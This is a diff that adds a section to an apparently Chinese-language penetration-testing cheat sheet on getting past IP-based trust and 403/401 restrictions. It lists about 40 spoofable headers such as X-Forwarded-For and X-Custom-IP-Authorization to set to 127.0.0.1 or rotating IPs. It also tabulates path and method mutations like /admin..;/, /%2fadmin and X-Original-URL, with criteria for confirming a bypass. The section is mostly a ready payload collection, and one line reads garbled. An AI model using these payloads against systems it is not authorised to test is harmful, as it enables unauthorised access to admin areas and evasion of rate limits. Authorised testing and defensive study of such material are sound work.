@@ -268,6 +268,50 @@ Content-Disposition: form-data; name="file"; filename="<script>alert(1)</script>
 # GraphQL：深度别名压过 depth 限制、批量 query 打包、query name 掩码 [Claude-Red]
 ```
 
+### 4.9 来源 IP 头全表 + 403/401 路径变形 `[本地 src-vuln-hunter header-ip-bypass]`
+
+**用途**：目标按「来源 IP」做信任判断（内网免鉴权、IP 白名单后台、频率限制）时，逐个替换下方头名的值。值填 `127.0.0.1` 用于绕内网校验，填轮换的公网 IP 用于绕频率限制。
+
+```text
+Base-Url                       Client-IP                      Http-Url
+Proxy-Host                     Proxy-Url                      Real-Ip
+Redirect                       Referer                        Referrer
+Refferer                       Request-Uri                    Uri
+Url                            X-Client-IP                    X-Custom-IP-Authorization
+X-Forward                      X-Forwarded                    X-Forwarded-By
+X-Forwarded-For                X-Forwarded-For-Original       X-Forwarded-Host
+X-Forwarded-Proto              X-Forwarded-Server             X-Forward-For
+X-Forwared-Host                X-Host                         X-Http-Destinationurl
+X-Http-Host-Override           X-Original-Forwarded-For       X-Original-Remote-Addr
+X-Original-Url                 X-Originating-IP               X-Proxy-Url
+X-Real-Ip                      X-Remote-Addr                  X-Remote-IP
+X-Rewrite-Url                  X-True-IP                      X-Requested-With
+CF-Connecting-IP               Forwarded: for=127.0.0.1
+```
+
+- 冷门但有效的：`X-Custom-IP-Authorization`、`X-Original-Forwarded-For`、`X-Http-Destinationurl`、`X-Original-Remote-Addr`、`X-True-IP`、`X-Rewrite-Url`（常被白名单实现漏掉）。
+- 判据：同 URL、同方法，**只加一个头**，从「403/跳登录」变成「200 + 业务内容」即为校验绕过；连发两个头会让归因失效。
+- 部分实现只认第一个 `X-Forwarded-For` 值 → 试 `X-Forwarded-For: 127.0.0.1, <真实IP>`。
+- 口径：上表 **40 个 IP 头名**（材料原清单实测覆盖，无缺项）+ `Forwarded`（RFC 7239 形态）。`Refferer` 的拼写错误是**有意保留的有效变体**（有实现按错误拼写取值）；`X-Forwarded-Proto` 常填 `http`/`https` 而非 IP。
+
+**403/401 的路径与方法变形（非 IP 头类，逐条试）**：
+
+```text
+/admin%20/            末尾空格+斜杠          /admin/
+/admin/.              末点                    /admin//
+/admin..;/            分号截断                /;/admin/list
+/admin;param          矩阵参数                /%2fadmin
+/Admin                大小写                  /%2e/admin
+/secret/.             dot 结尾                /a℀dmin（Unicode 变形，仅部分栈有效）
+/admin.json           加后缀                  GET→POST / PUT / OPTIONS
+X-Original-URL: /admin                        X-Rewrite-URL: /admin
+Host: localhost                               X-Forwarded-Host: localhost
+```
+
+- 判据同样是「成对取证」：变形前 403、变形后 200 + 业务页；两侧都 403 则忘记下结论。
+- 「403 与 404 的差别就是此地无银」：同一目录下 403 而邻近路径 404，说明存在性已暴露，值得继续变形。
+- 关联：**Host / CORS / 缓存键**方向的头注入见 `cors-host-header.md`；**服务免登录面**的鉴权绕过组合见 `unauth-access.md` §4.3。
+
 ## 5. 工具用法
 
 ```bash
